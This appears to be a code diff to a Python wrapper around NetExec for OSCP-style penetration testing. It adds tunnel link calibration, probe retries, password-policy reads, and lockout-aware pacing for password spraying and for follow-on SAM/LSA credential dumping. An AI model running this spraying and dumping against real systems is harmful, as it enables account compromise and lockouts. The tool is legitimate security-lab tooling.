@@ -181,6 +181,20 @@ PORT_PROBE_TIMEOUT       = 2.0
 MAX_CONSECUTIVE_TIMEOUTS = 3
 DEFAULT_MAX_CIDR_HOSTS   = 1024
 DEFAULT_SPRAY_DELAY      = 0     # no delay by default (OSCP boxes have no lockout)
+TUNNEL_WORKERS_CAP       = 5     # per-target worker ceiling over a pivot tunnel (fallback)
+TUNNEL_TARGET_CAP        = 2     # parallel-target ceiling over a pivot tunnel (fallback)
+# Link calibration: measure a tunnel's tolerance for concurrent connections and
+# size the fan-out to it, instead of the fixed caps above.
+CAL_LEVELS               = (4, 8, 16, 24, 32)   # concurrency levels to probe
+CAL_SUCCESS_MIN          = 0.90  # a level is safe only if >=90% of connects land
+CAL_LATENCY_INFLATION    = 3.0   # ...and p95 connect time stays within 3x baseline
+CAL_LATENCY_FLOOR        = 0.75  # but never call <=this seconds "congested" (fast link)
+CAL_ABS_CEIL             = 5.0   # absolute p95 ceiling, seconds
+CAL_BASE_SAMPLES         = 3     # sequential connects for the baseline RTT
+LOCKOUT_SAFE_MARGIN      = 1     # stay this many attempts below the lockout threshold
+LOCKOUT_DEFAULT_WINDOW   = 30    # minutes to assume when a policy is read but its window isn't
+CONSERVATIVE_SPRAY_DELAY = 1     # seconds between rounds when the policy can't be read
+NMAP_SPRAY_QUICK_TOP     = 5000  # spray's default nmap depth (top-N); hit hosts upgrade to full
 WORDLIST                 = "/usr/share/wordlists/rockyou.txt"
 HOME                     = os.path.expanduser("~")   # for RDP /drive share, not hardcoded
 # Default Windows shares — seeing these tells you nothing. ANYTHING else that is
@@ -414,6 +428,19 @@ def _is_pivot_dev(dev: str) -> bool:
     if re.match(r"(ligolo|tun|tap|wg|ppp)", dev):
         return True
     return os.path.exists(os.path.join(_SYS_NET, dev, "tun_flags"))
+
+
+def _iface_down(dev: str) -> bool:
+    """True only when the kernel reports the interface operationally DOWN.
+    TUN devices commonly report 'unknown' while perfectly up, so only an
+    explicit 'down' counts — a healthy tunnel is never a false positive."""
+    if not dev:
+        return False
+    try:
+        with open(os.path.join(_SYS_NET, dev, "operstate")) as fh:
+            return fh.read().strip().lower() == "down"
+    except OSError:
+        return False
 
 
 def _nxc_noise(text: str) -> str | None:
@@ -1091,17 +1118,26 @@ def parse_protocol_list(spec: str|None) -> list[str]:
 
 
 # ─── Port probe ────────────────────────────────────────────────────────
-def tcp_probe(host: str, port: int) -> bool:
-    try:
-        with socket.create_connection((host, port), timeout=PORT_PROBE_TIMEOUT):
-            return True
-    except (OSError, socket.timeout):
-        return False
+def tcp_probe(host: str, port: int,
+              timeout: float = PORT_PROBE_TIMEOUT, retries: int = 1) -> bool:
+    # retries>1 for lossy pivot tunnels: a single dropped SYN must not make a
+    # live port look closed. Only a failure retries; a hit returns immediately.
+    for attempt in range(max(1, retries)):
+        try:
+            with socket.create_connection((host, port), timeout=timeout):
+                return True
+        except (OSError, socket.timeout):
+            if attempt + 1 < retries:
+                continue
+            return False
+    return False
 
-def probe_protocols(host: str, protos: list[str]) -> list[str]:
+def probe_protocols(host: str, protos: list[str],
+                    timeout: float = PORT_PROBE_TIMEOUT, retries: int = 1) -> list[str]:
     open_set: set[str] = set()
     with ThreadPoolExecutor(max_workers=10) as pool:
-        futs = {pool.submit(tcp_probe, host, PROTOCOL_PORTS[p]): p for p in protos}
+        futs = {pool.submit(tcp_probe, host, PROTOCOL_PORTS[p], timeout, retries): p
+                for p in protos}
         for f in as_completed(futs):
             try:
                 if f.result(): open_set.add(futs[f])
@@ -1138,7 +1174,8 @@ class NxcPlus:
                  protocols, log_file, creds_file, json_out, save_file, script_file,
                  workers, target_workers, quiet, verbose, debug, no_port_probe, extra_hash,
                  spray, spray_delay, auto_enum, timeout_skip, deleg=True,
-                 domain=None, notify=True,
+                 domain=None, notify=True, force_tunnel=False, no_ad=False,
+                 no_calibrate=False, deep=False, nmap_depth_explicit=False,
                  nmap=True, nmap_full=True, nmap_top=1000, nmap_rate=5000,
                  nmap_timeout=300, nmap_portlist=""):
         self.nmap_portlist = nmap_portlist
@@ -1171,6 +1208,30 @@ class NxcPlus:
         self.timeout_skip = timeout_skip
         self.deleg        = deleg
         self.domain       = domain
+        self.no_ad        = no_ad
+        self._auto_no_ad  = False    # set when tun0 (exam VPN) auto-skips the lockout check
+        self.force_tunnel = force_tunnel
+        self.no_calibrate = no_calibrate
+        self.deep         = deep                     # --deep: full all-ports everywhere
+        self._nmap_depth_explicit = nmap_depth_explicit  # user set --quick/--nmap-top/--ports
+        self._spray_full_on_hit   = False            # set in spray when quick-default is active
+
+        # Set by the lockout pre-flight when the policy forces a 1-attempt-per-
+        # account-per-round spray (threshold so low that hitting every open AD
+        # protocol in one round would risk the account).
+        self._spray_single_proto = False
+        self._primary_proto      = "smb"
+        # Lockout state. _user_spray_delay is the floor the user asked for (auto
+        # tuning never goes below it). _policy_known flips true once we've read a
+        # real policy — if the pre-flight had to guess, the first valid cred mid
+        # spray triggers a re-read so we can relax (or tighten) the pacing.
+        self._user_spray_delay   = spray_delay
+        self._policy_known       = False
+        self._policy_attempts    = 0
+        # One shared, cached discovery pass (host -> open nxc protocols). The
+        # calibration, the lockout pre-flight and the spray all read it, so a
+        # lossy tunnel can't make them disagree about which hosts are up.
+        self._alive: dict[str, list[str]] | None = None
         # Desktop popup on every hit, so you know it's working without watching
         # the terminal. On only when asked for, a notify-send is on PATH, and a
         # display is attached (headless/SSH-no-X gets nothing, silently).
@@ -1190,6 +1251,8 @@ class NxcPlus:
         self._notified: set[str] = set() # dedupe key per popup (ip:user:admin)
         self._scan_total = len(targets)
         self._current_proto = ""
+        self._overall_noun  = "hosts"    # relabelled per mode (spray: rounds)
+        self._current_noun  = "protos"   # relabelled per mode (spray: ips)
         self.identity_lock = threading.Lock()
         self._reuse_pivots: list = []
         self._spin_frames = "⠋⠙⠹⠸⠼⠴⠦⠧⠇⠏"
@@ -1197,7 +1260,7 @@ class NxcPlus:
         self._scan_start = 0.0
         self._phase = ""                 # what's happening now (module/proto label)
         self._hb_run = threading.Event()
-        self._hb_pause = False           # silence spinner during spray-delay countdown
+        self._hb_pause = threading.Event()   # set => silence spinner during spray-delay countdown
         self._hb_thread: threading.Thread | None = None
         self._nmap_pool = ThreadPoolExecutor(max_workers=max(1, self.target_workers))
         # One nmap per host, shared across spray rounds and target workers.
@@ -1243,14 +1306,14 @@ class NxcPlus:
         overall = ""
         if self._scan_total > 1:
             ob = self._bar(self._scan_done, self._scan_total, 20)
-            overall = f"{DIM}{ob}{RESET} {self._scan_done}/{self._scan_total} hosts"
+            overall = f"{DIM}{ob}{RESET} {self._scan_done}/{self._scan_total} {self._overall_noun}"
         current = ""
         phase = self._phase or self._current_proto
         if self._total > 0:
             tb = self._bar(self._done, self._total, 15)
             label = f"  {phase}" if phase else ""
             current = (f"  {DIM}│{RESET}  {DIM}{tb} "
-                       f"{self._done}/{self._total} protos{label}{RESET}")
+                       f"{self._done}/{self._total} {self._current_noun}{label}{RESET}")
         elif phase:
             current = f"  {DIM}│{RESET} {phase}"
         # live hit tally — ticks up the instant a login lands, so the bar itself
@@ -1282,7 +1345,7 @@ class NxcPlus:
         if self.quiet or not sys.stderr.isatty():
             return
         while self._hb_run.is_set() and not self._stop.is_set():
-            if not self._hb_pause:
+            if not self._hb_pause.is_set():
                 with self._progress_lock:
                     self._spin_i += 1
                     self._redraw()
@@ -1319,7 +1382,7 @@ class NxcPlus:
         i = 0
         scope = (f"port {self.nmap_portlist}" if self.nmap_portlist
                  else "all 65535 ports" if self.nmap_full else f"top {self.nmap_top} ports")
-        if self._tunneled(ip):
+        if self._link_tunneled(ip):
             scope += " · via tunnel, gentler timing"
         while not future.done() and not self._stop.is_set():
             with self._progress_lock:
@@ -1441,15 +1504,233 @@ class NxcPlus:
         dev, _ = _route_to(ip)
         return _is_pivot_dev(dev)
 
-    def _nmap_scan(self, ip: str) -> list[tuple[int, str, str]]:
+    def _link_tunneled(self, ip: str) -> bool:
+        """Route detection, OR'd with --tunnel which forces the gentle path for
+        every target (a double-pivot the route table can't see as lossy)."""
+        return getattr(self, "force_tunnel", False) or self._tunneled(ip)
+
+    def _probe_kw(self) -> dict:
+        """TCP-probe options tuned to the link: over a pivot tunnel, retry and
+        wait longer so a dropped SYN doesn't make a live host/port look closed
+        (which was reporting '0 open ports' / 'no port to measure' on good DCs)."""
+        sample = self.targets[0] if self.targets else None
+        if self.force_tunnel or (sample is not None and self._tunneled(sample)):
+            return {"timeout": 3.0, "retries": 3}
+        return {}
+
+    def _live_hosts(self) -> dict[str, list[str]]:
+        """Discover, ONCE, which targets answer on an nxc-protocol port and what
+        is open. Cached and shared by the calibration, the lockout pre-flight and
+        the spray, so a lossy tunnel can't make them disagree (calibration saying
+        'no port' while the spray finds the host alive). Tunnel-tolerant probe."""
+        if self._alive is not None:
+            return self._alive
+        if self.no_port_probe:
+            self._alive = {t: list(self.protocols) for t in self.targets}
+            return self._alive
+        targets = list(self.targets)
+        pk = self._probe_kw()
+        to, rt = pk.get("timeout", PORT_PROBE_TIMEOUT), pk.get("retries", 1)
+        if not self.quiet:
+            how = " (tunnel: retrying probes)" if rt > 1 else ""
+            print_info("[*]", f"discovering live hosts among {len(targets)} target(s){how} ...")
+        conc = min(len(targets), max(self.workers, 40)) or 1
+        alive: dict[str, list[str]] = {}
+        with ThreadPoolExecutor(max_workers=conc) as pool:
+            futs = {pool.submit(probe_protocols, t, self.protocols, to, rt): t
+                    for t in targets}
+            for f in as_completed(futs):
+                if self._stop.is_set():
+                    break
+                t = futs[f]
+                try:
+                    protos = f.result()
+                    if protos:
+                        alive[t] = protos
+                except Exception:
+                    pass
+        if not self.quiet:
+            print_info("[*]", f"alive: {len(alive)}/{len(targets)} target(s)")
+        self._alive = alive
+        return alive
+
+    @staticmethod
+    def _ping(host: str) -> bool:
+        """One ICMP echo, 2s wait. True if it replies. Used only to explain WHY
+        nothing was reachable — note ICMP often doesn't traverse a pivot."""
+        try:
+            r = subprocess.run(["ping", "-c", "1", "-W", "2", host],
+                               capture_output=True, timeout=5)
+            return r.returncode == 0
+        except (OSError, subprocess.SubprocessError):
+            return False
+
+    def _unreachable_msg(self) -> str:
+        """Why is nothing reachable? Diagnose instead of a generic dead-end:
+        no route -> say so; a DOWN tunnel iface -> name the dropped pivot; else
+        fall back to a ping and report what came back (up-but-filtered vs no
+        reply), flagging that ICMP may not cross a pivot."""
+        sample = self.targets[0] if self.targets else None
+        if not sample:
+            return "no reachable targets"
+        dev, _ = _route_to(sample)
+        if not dev:
+            return (f"no route to {sample} — the routing table has no path to it. "
+                    f"Add a route, or bring the tunnel up, and re-run.")
+        if _iface_down(dev):
+            kind = "pivot tunnel" if _is_pivot_dev(dev) else "interface"
+            return (f"nothing reachable — the {kind} '{dev}' that routes to "
+                    f"{sample} is DOWN. Bring it back up (e.g. your ligolo "
+                    f"agent/relay), confirm with `ip link show {dev}`, and re-run.")
+        # route exists and the iface is up, but no nxc port answered — ping to
+        # tell "up but filtered" from "down", and say what happened.
+        pivot = _is_pivot_dev(dev)
+        if self._ping(sample):
+            return (f"no nxc port answered on {sample}, but it replies to ping — "
+                    f"host is UP, those ports are filtered or closed (firewall?). "
+                    f"Try --ports / other protocols, or check creds.")
+        note = ("  (ICMP often doesn't cross a pivot, so no reply isn't conclusive "
+                "over a tunnel)" if pivot else "")
+        return (f"nothing reachable — {sample} gave no open nxc port and no ping "
+                f"reply via '{dev}'. Host down or fully filtered.{note}")
+
+    @staticmethod
+    def _tcp_connect_time(host: str, port: int, timeout: float) -> float | None:
+        """Seconds to complete a TCP handshake, or None if it failed/timed out."""
+        start = time.perf_counter()
+        try:
+            with socket.create_connection((host, port), timeout=timeout):
+                return time.perf_counter() - start
+        except (OSError, socket.timeout):
+            return None
+
+    @staticmethod
+    def _p95(values: list[float]) -> float:
+        s = sorted(values)
+        if not s:
+            return 0.0
+        return s[min(len(s) - 1, int(round(0.95 * (len(s) - 1))))]
+
+    def _resize_nmap_pool(self) -> None:
+        """Calibration runs before any nmap is submitted, so it's safe to swap
+        the background pool for one sized to the (possibly reduced) target count."""
+        try:
+            self._nmap_pool.shutdown(wait=False)
+        except Exception:
+            pass
+        self._nmap_pool = ThreadPoolExecutor(max_workers=max(1, self.target_workers))
+
+    def _calibrate_link(self) -> None:
+        """When the scan runs over a pivot tunnel (ligolo etc.), measure how many
+        concurrent connections the link actually tolerates and size the fan-out
+        to it, instead of a fixed guess. Fully automatic: runs whenever a pivot
+        tunnel is detected (or --tunnel forces it); no flag needed. --no-calibrate
+        falls back to the fixed caps. A direct LAN or the exam VPN (tun0) is
+        skipped (the pivots are the lossy links that get the big slow scans).
+
+        workers / target_workers are tuned within their current values as a
+        ceiling, so a fast link climbs back toward normal speed and a lossy one
+        is throttled, but neither goes past what was asked for.
+        """
+        sample = self.targets[0] if self.targets else None
+        tunneled = self.force_tunnel or (sample is not None and self._tunneled(sample))
+        if not tunneled:
+            return   # direct LAN / exam VPN: not the lossy pivot we calibrate
+
+        def _fixed_cap(reason: str) -> None:
+            self.workers        = min(self.workers, TUNNEL_WORKERS_CAP)
+            self.target_workers = min(self.target_workers, TUNNEL_TARGET_CAP)
+            self._resize_nmap_pool()
+            if not self.quiet:
+                print_info("[*]", f"tunnel: {reason} — capping at "
+                                  f"{self.target_workers} targets x {self.workers} workers")
+
+        if self.no_calibrate:
+            _fixed_cap("calibration off (--no-calibrate)")
+            return
+
+        # Measure against a host the shared discovery already confirmed alive —
+        # so calibration can't claim "no port" on a box the scan then reaches.
+        host = port = None
+        for h, protos in self._live_hosts().items():
+            host = h
+            port = PROTOCOL_PORTS["smb"] if "smb" in protos else PROTOCOL_PORTS[protos[0]]
+            break
+        if not host:
+            _fixed_cap("no reachable host to measure (lossy link?)")
+            return
+
+        print_info("[*]", f"link calibration — measuring {host}:{port} over the tunnel ...")
+
+        base = [t for t in (self._tcp_connect_time(host, port, 3.0)
+                            for _ in range(CAL_BASE_SAMPLES)) if t is not None]
+        if not base:
+            _fixed_cap("host stopped answering")
+            return
+        base_rtt = sorted(base)[len(base) // 2]
+        budget   = min(CAL_ABS_CEIL, max(base_rtt * CAL_LATENCY_INFLATION, CAL_LATENCY_FLOOR))
+        timeout  = max(2.0, budget * 1.5)
+
+        # Ramp concurrency; the knee is the last level that stayed fast + lossless.
+        knee = 0
+        for level in CAL_LEVELS:
+            if self._stop.is_set():
+                break
+            lat: list[float] = []
+            with ThreadPoolExecutor(max_workers=level) as pool:
+                futs = [pool.submit(self._tcp_connect_time, host, port, timeout)
+                        for _ in range(level)]
+                for f in as_completed(futs):
+                    try:
+                        v = f.result()
+                    except Exception:
+                        v = None
+                    if v is not None:
+                        lat.append(v)
+            success = len(lat) / level
+            p95 = self._p95(lat) if lat else timeout
+            if success >= CAL_SUCCESS_MIN and p95 <= budget:
+                knee = level
+            else:
+                break
+
+        if knee == 0:
+            self.workers = min(self.workers, 2)
+            self.target_workers = 1
+            self._resize_nmap_pool()
+            if not self.quiet:
+                print_info("[!]", f"link calibration — lossy even at {CAL_LEVELS[0]} "
+                                  f"conns (base {int(base_rtt * 1000)}ms) → 1 target x "
+                                  f"{self.workers} workers")
+            return
+
+        # Split the tolerated budget into targets x workers, biased to fewer
+        # targets (each target also spawns nmap + many nxc processes).
+        tw = max(1, min(self.target_workers, knee // 4))
+        w  = max(2, min(self.workers, knee // tw))
+        before = (self.target_workers, self.workers)
+        self.target_workers, self.workers = tw, w
+        self._resize_nmap_pool()
+        if not self.quiet:
+            print_info("[+]", f"link calibration — base {int(base_rtt * 1000)}ms, safe "
+                              f"concurrency ~{knee} → {tw} targets x {w} workers "
+                              f"(was {before[0]} x {before[1]})")
+
+    def _nmap_scan(self, ip: str, full: bool | None = None) -> list[tuple[int, str, str]]:
         """Service scan. Default: all 65535 TCP ports in two stages (find the
         open ones fast, then -sV only those). --quick: nmap's top ports only.
+
+        full overrides the configured depth for one call: True forces the full
+        all-ports scan (spray upgrades a hit host to this), None uses the run's
+        settings.
 
         Through a pivot tunnel (ligolo) the link is lossy, so switch to -T3
         with retries and drop --min-rate (a forced send floor just bleeds
         packets over a tunnel). Direct-LAN targets keep the fast -T4 path.
         """
-        tunneled = self._tunneled(ip)
+        use_portlist = self.nmap_portlist if full is None else ""
+        use_full     = self.nmap_full if full is None else full
+        tunneled = self._link_tunneled(ip)
         timing = ["-T3", "--max-retries", "2"] if tunneled else ["-T4"]
         # --min-rate only on a direct LAN with a bounded sweep: it forces a
         # send floor that drops packets over a tunnel, and is already unsafe
@@ -1459,13 +1740,13 @@ class NxcPlus:
                 i = cmd.index("-oG")  # insert flags before the output flags
                 cmd[i-1:i-1] = ["--min-rate", str(self.nmap_rate)]
             return cmd
-        if self.nmap_portlist:
+        if use_portlist:
             # --ports: service-scan exactly the ports asked for
-            c = ["nmap", "-Pn", "--open", "-sV", "-p", self.nmap_portlist, *timing, ip, "-oG", "-"]
+            c = ["nmap", "-Pn", "--open", "-sV", "-p", use_portlist, *timing, ip, "-oG", "-"]
             so, _, t = self._run_proc(c, self.nmap_timeout)
             if t: return []
             svc = self._parse_nmap_grep(so)
-        elif self.nmap_full:
+        elif use_full:
             c1 = with_rate(["nmap", "-Pn", "--open", "-p-", *timing, ip, "-oG", "-"], True)
             so1, _, t1 = self._run_proc(c1, self.nmap_timeout)
             if t1: return []
@@ -1510,7 +1791,7 @@ class NxcPlus:
         scope_label = "local" if local_auth else "domain"
         port = PROTOCOL_PORTS.get(proto, 0)
         had_output = False
-        tunneled = self._tunneled(target)
+        tunneled = self._link_tunneled(target)
 
         # These protocols have no notion of a domain, so the local pass would
         # send the exact same command as the domain pass. Run it once.
@@ -1670,6 +1951,20 @@ class NxcPlus:
     _LSA_KEYS = ("aes256-cts", "aes128-cts", "des-cbc", "plain_password_hex",
                  "dpapi_machinekey", "dpapi_userkey", "NL$KM")
 
+    def _enrich(self, result: "TargetResult") -> None:
+        """Run the post-hit credentialed enumeration on a result: shares on an
+        anon/guest hit, and the full cred-enum ladder on a valid SMB login. Slow
+        over a tunnel (non-admin steps time out), so spray calls this once at the
+        end rather than inside every round."""
+        if not self.auto_enum or self._stop.is_set():
+            return
+        if result.anon_smb or result.guests:
+            result.share_lines = self._auto_enum_shares(result.real_ip, result.hostname)
+        smb_ok = next((s for s in result.successes if s.protocol == "smb"), None)
+        if smb_ok:
+            result.cred_enum = self._cred_enum(
+                result.real_ip, smb_ok, result, is_dc=result.is_dc)
+
     def _cred_enum(self, ip: str, s: Success, result: "TargetResult",
                    is_dc: bool = False) -> list[tuple[str, list[str]]]:
         """With a WINNING cred, pull data. Enumeration ladder by access level:
@@ -1696,7 +1991,7 @@ class NxcPlus:
             checks += [("SAM hashes (local)",   base() + ["--sam"]),
                        ("LSA secrets",          base() + ["--lsa"])]
         out: list[tuple[str, list[str]]] = []
-        tunneled = self._tunneled(ip)
+        tunneled = self._link_tunneled(ip)
         for label, cmd in checks:
             if self._stop.is_set(): break
             with self._progress_lock:
@@ -1818,6 +2113,206 @@ class NxcPlus:
             return [f"no lockout — spray freely" + (f" (min len {minlen})" if minlen else "")]
         return [f"LOCKOUT {thr} attempts (min len {minlen or '?'}) — use --spray"]
 
+    @staticmethod
+    def _parse_lockout(stdout: str) -> tuple[int | None, int | None]:
+        """Read a password policy (nxc --pass-pol) and return
+        (threshold, reset_window_minutes).
+
+        threshold: 0 means lockout is disabled, N>0 is the bad-password count
+                   that locks an account, None means the policy wasn't found.
+        window:    minutes the DC counts bad passwords over before the counter
+                   resets (the "observation window"), or None if unreadable.
+        """
+        thr: int | None = None
+        win: int | None = None
+        for raw in _ANSI_RE.sub("", stdout).splitlines():
+            m = re.search(r"Account Lockout Threshold:\s*(\S+)", raw, re.I)
+            if m:
+                v = m.group(1).strip().lower()
+                thr = 0 if v in ("none", "0", "disabled", "") else \
+                      (int(re.sub(r"\D", "", v)) if re.search(r"\d", v) else 0)
+            # Observation window appears under a few names across nxc/DC versions.
+            m = re.search(r"(?:Reset Account Lockout Counter|Account Lockout "
+                          r"(?:Observation )?Window)[^:]*:\s*(.+)", raw, re.I)
+            if m:
+                txt = m.group(1).strip()
+                hm = re.search(r"(\d+)\s*hour", txt, re.I)
+                mm = re.search(r"(\d+)\s*min",  txt, re.I)
+                dur = re.search(r"(\d+):(\d+):(\d+)", txt)   # H:MM:SS form
+                if hm or mm:
+                    win = (int(hm.group(1)) * 60 if hm else 0) + (int(mm.group(1)) if mm else 0)
+                elif dur:
+                    win = int(dur.group(1)) * 60 + int(dur.group(2))
+                elif re.fullmatch(r"\d+", txt):
+                    win = int(txt)               # bare number: assume minutes
+        return thr, win
+
+    def _tune_for_oscp_link(self) -> None:
+        """OSCP links — the exam VPN (tun0) AND the ligolo pivots to the internal
+        AD — have no account lockout. So don't throttle: run the fast creds-first
+        spray with no delay (so the top-5000/full-on-hit scan and deferred enum
+        still apply and a pivot never gets the big all-ports scan), and let the
+        pivot's link calibration size the concurrency. A direct LAN keeps the
+        lockout-aware default (a real/home AD may lock). Honours an explicit
+        --spray / --no-ad / --spray-delay / --deep (left untouched)."""
+        if (not self.targets or self.no_ad or self.spray
+                or self._user_spray_delay != 0 or self.recon_only or not self.creds):
+            return
+        dev, _ = _route_to(self.targets[0])
+        if dev == "tun0" or _is_pivot_dev(dev):
+            self.spray = True
+            self.spray_delay = 0
+            self._policy_known = True      # no lockout here: skip the pre-flight read + re-check
+            if not self.quiet:
+                where = "exam VPN (tun0)" if dev == "tun0" else f"pivot tunnel ({dev})"
+                print_info("[*]", f"{where} — no lockout (OSCP); fast spray, no delay, "
+                                  f"link-calibrated  (--no-ad / --spray-delay to change)")
+
+    def _lockout_preflight(self) -> None:
+        """Best-effort read of the domain password policy *before* any auth
+        testing, so the default run picks the fastest SAFE mode:
+
+            no lockout (threshold 0) -> stay parallel (fast)
+            lockout N                -> spray, round delay derived from N, the
+                                        observation window and how many creds
+                                        we have; single-protocol per round if
+                                        one round of every open AD proto would
+                                        already risk the account
+            policy unreadable        -> conservative spray (assume lockout)
+
+        Skipped with --no-ad, in recon-only mode, if the user already chose
+        --spray, or if SMB isn't in scope (nothing to read --pass-pol against).
+        """
+        if (self.no_ad or self.recon_only or self.spray
+                or "smb" not in self.protocols):
+            # the auto exam-VPN skip prints its own line; only the explicit
+            # --no-ad needs announcing here
+            if self.no_ad and not self._auto_no_ad and not self.quiet:
+                print_info("[*]", "--no-ad: skipping lockout check, full-speed parallel")
+            return
+
+        # Ask a host the shared discovery already found with SMB open.
+        probe_host = next((h for h, protos in self._live_hosts().items()
+                           if "smb" in protos), None)
+        if not probe_host:
+            return   # no SMB in reach — leave the default (parallel) alone
+
+        # Try the cheapest reads first: a null then a guest session cost no
+        # account's bad-password counter. Only fall back to a real cred (one
+        # attempt, SMB only) if anonymous policy reads are blocked.
+        attempts = [("", "", "null session"), ("guest", "", "guest")]
+        if self.creds:
+            c0 = self.creds[0]
+            if not c0.is_hash and not c0.is_kerberos:
+                attempts.append((c0.user, c0.secret, f"cred {c0.user}"))
+
+        print_info("[*]", f"lockout pre-flight — reading password policy from {probe_host} ...")
+        thr = win = None
+        for user, secret, how in attempts:
+            if self._stop.is_set():
+                return
+            cmd = ["nxc", "smb", probe_host, "-u", user, "-p", secret,
+                   "--pass-pol", "--timeout", str(NETEXEC_TIMEOUT), "--log", self.log_file]
+            if self.domain and user not in ("", "guest"):
+                cmd.extend(["-d", self.domain])
+            try:
+                out, _, timed = self._run_proc(cmd, SUBPROCESS_TIMEOUT)
+            except InterruptedError:
+                return
+            if timed:
+                continue
+            thr, win = self._parse_lockout(out)
+            if thr is not None:
+                break   # got a policy
+
+        if thr is None:
+            self.spray = True
+            self.spray_delay = max(self._user_spray_delay, CONSERVATIVE_SPRAY_DELAY)
+            print_info("[!]", "could not read password policy — assuming lockout; "
+                              f"spray mode, {self.spray_delay}s between rounds. Will "
+                              "re-check on the first valid cred (--no-ad to skip).")
+            return   # _policy_known stays False: re-check once a cred lands
+
+        self._policy_known = True
+        if thr == 0:
+            print_info("[+]", "no lockout policy — running fast parallel mode")
+            return
+
+        note = self._size_spray_cadence(thr, win, max(1, len(self.creds)))
+        print_info("[+]", f"lockout detected ({note}) — spray mode")
+
+    def _size_spray_cadence(self, thr: int, win: int | None, rounds: int) -> str:
+        """Enable spray and size the round cadence to a lockout policy for
+        `rounds` remaining credential rounds. Sets spray / spray_delay /
+        single-proto and returns a human-readable note. Never paces below the
+        delay the user asked for. Shared by the pre-flight and the mid-spray
+        re-check so both reason about lockout identically."""
+        import math
+        self.spray = True
+        window  = win or LOCKOUT_DEFAULT_WINDOW
+        allowed = max(1, thr - LOCKOUT_SAFE_MARGIN)
+        ad_open = [p for p in self.protocols if p in WINDOWS_PROTOS]
+        per_round = max(1, len(ad_open))
+        if per_round > allowed:
+            # One round against every open AD protocol would already blow the
+            # threshold — test creds on a single protocol per round instead.
+            self._spray_single_proto = True
+            self._primary_proto = "smb" if "smb" in ad_open else (ad_open[0] if ad_open else "smb")
+            per_round = 1
+        else:
+            self._spray_single_proto = False
+        rounds_per_window = max(1, allowed // per_round)
+        delay = 0 if rounds <= rounds_per_window else \
+            int(math.ceil(window * 60 / rounds_per_window))
+        self.spray_delay = max(self._user_spray_delay, delay)
+
+        detail = (f"threshold {thr}, window {window}m" if win
+                  else f"threshold {thr}, window ~{window}m (assumed)")
+        note = detail
+        if self._spray_single_proto:
+            note += f", 1 proto/round ({self._primary_proto})"
+        note += (f", {self.spray_delay}s between rounds" if self.spray_delay
+                 else ", no delay needed")
+        return note
+
+    def _recheck_policy_with_cred(self, s: "Success", host: str, rounds_left: int) -> None:
+        """A valid credential just landed — read the real password policy with
+        it and retune the remaining spray rounds. The pre-flight had to guess
+        (conservative) because no null/guest/offered cred could read the policy;
+        now we can. Matches the hit's scope (--local-auth for a local account,
+        domain otherwise), since that's the policy governing it. Latches only on
+        a SUCCESSFUL read, so a non-admin hit that can't read it doesn't stop a
+        later admin/Pwn3d hit from retuning the pacing."""
+        self._policy_attempts += 1
+        cmd = ["nxc", "smb", host, "-u", s.user]
+        if s.auth_type == AuthType.HASH:       cmd += ["-H", s.secret]
+        elif s.auth_type == AuthType.KERBEROS: cmd += ["--use-kcache"]
+        else:                                  cmd += ["-p", s.secret]
+        if s.local_auth:  cmd.append("--local-auth")
+        elif self.domain: cmd += ["-d", self.domain]
+        cmd += ["--pass-pol", "--timeout", str(NETEXEC_TIMEOUT), "--log", self.log_file]
+        try:
+            out, _, timed = self._run_proc(cmd, SUBPROCESS_TIMEOUT)
+        except InterruptedError:
+            return
+        if timed:
+            return
+        thr, win = self._parse_lockout(out)
+        if thr is None:
+            return   # this cred couldn't read it — leave the door open for a later hit
+        self._policy_known = True   # latch only now that we've actually read a policy
+        old = self.spray_delay
+        self._clear_progress()
+        if thr == 0:
+            self.spray_delay = self._user_spray_delay
+            self._spray_single_proto = False
+            print_info("[+]", f"policy via {s.user}: no lockout — dropping delay "
+                              f"{old}s→{self.spray_delay}s, full speed for the rest")
+        else:
+            note = self._size_spray_cadence(thr, win, max(1, rounds_left))
+            print_info("[+]", f"policy via {s.user}: {note} "
+                              f"(delay {old}s→{self.spray_delay}s)")
+
     def _parse_interfaces(self, stdout: str, host_ip: str,
                           result: "TargetResult") -> list[str]:
         pivots, shown = set(), []
@@ -1899,7 +2394,12 @@ class NxcPlus:
     # ── one target ─────────────────────────────────────────────────────
     def _scan_target(self, target: str,
                      preprobed_protos: list[str]|None = None,
-                     show_progress: bool = True) -> TargetResult:
+                     show_progress: bool = True,
+                     await_nmap: bool = True,
+                     do_enum: bool = True) -> TargetResult:
+        # await_nmap=False / do_enum=False: skip the slow service scan and the
+        # credentialed enum here and let the caller run them later. Spray uses
+        # this so the fast cred rounds aren't held hostage to either.
         result = TargetResult(target=target)
         start = time.time()
 
@@ -1908,7 +2408,7 @@ class NxcPlus:
         elif self.no_port_probe:
             open_protos = list(self.protocols)
         else:
-            open_protos = probe_protocols(target, self.protocols)
+            open_protos = probe_protocols(target, self.protocols, **self._probe_kw())
         result.open_protocols   = open_protos
         result.closed_protocols = [p for p in self.protocols if p not in open_protos]
 
@@ -1949,8 +2449,18 @@ class NxcPlus:
             "domain": "",
         }
         _ip = target; _host = ""
+
+        # Lockout-forced single-protocol spray: authenticate on just the primary
+        # AD protocol so a round costs one bad-password attempt per account, not
+        # one per open protocol. Other protocols still appear in the report and
+        # get enumerated later with a confirmed-valid cred (no lockout cost).
+        auth_protos = open_protos
+        if (self._spray_single_proto and self.spray and not self.recon_only
+                and self._primary_proto in open_protos):
+            auth_protos = [self._primary_proto]
+
         tasks: list[tuple[str,bool]] = []
-        for proto in open_protos:
+        for proto in auth_protos:
             tasks.append((proto, False))
             if proto in LOCAL_AUTH_PROTOS and not self.kerberos:
                 tasks.append((proto, True))
@@ -2019,21 +2529,15 @@ class NxcPlus:
                 ip = extract_ipv4(line)
                 if ip: result.real_ip = ip; break
 
-        # ── auto-enum shares on anon/guest hits ────────────────────────
-        if self.auto_enum and (result.anon_smb or result.guests):
-            result.share_lines = self._auto_enum_shares(
-                result.real_ip, result.hostname)
+        # Credentialed enumeration (shares, logged-on, SAM/LSA, GPP). Slow over a
+        # tunnel, so spray defers it (do_enum=False) and runs it once at the end
+        # instead of stalling every round — and, with it, the policy re-check.
+        if do_enum:
+            self._enrich(result)
 
-        # Credentialed enum: a valid SMB cred actually pulls shares (+ SAM/LSA on
-        # an admin hit) instead of just reporting that the login worked.
-        if self.auto_enum and not self._stop.is_set():
-            smb_ok = next((s for s in result.successes if s.protocol == "smb"), None)
-            if smb_ok:
-                result.cred_enum = self._cred_enum(
-                    result.real_ip, smb_ok, result, is_dc=result.is_dc)
-
-        # collect the background nmap service scan
